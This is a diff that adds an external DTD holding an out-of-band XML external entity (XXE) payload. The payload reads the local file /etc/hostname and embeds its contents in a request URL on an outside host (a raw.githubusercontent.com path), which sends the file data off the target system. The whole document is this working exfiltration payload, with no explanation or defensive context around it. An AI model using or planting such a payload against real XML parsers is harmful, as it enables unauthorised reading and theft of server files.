@@ -1,0 +1,4 @@
+<!ENTITY % data SYSTEM "file:///etc/hostname">
+<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'https://raw.githubusercontent.com/Raindayzz/pf-toctou/main/%data;'>">
+%eval;
+%exfil;
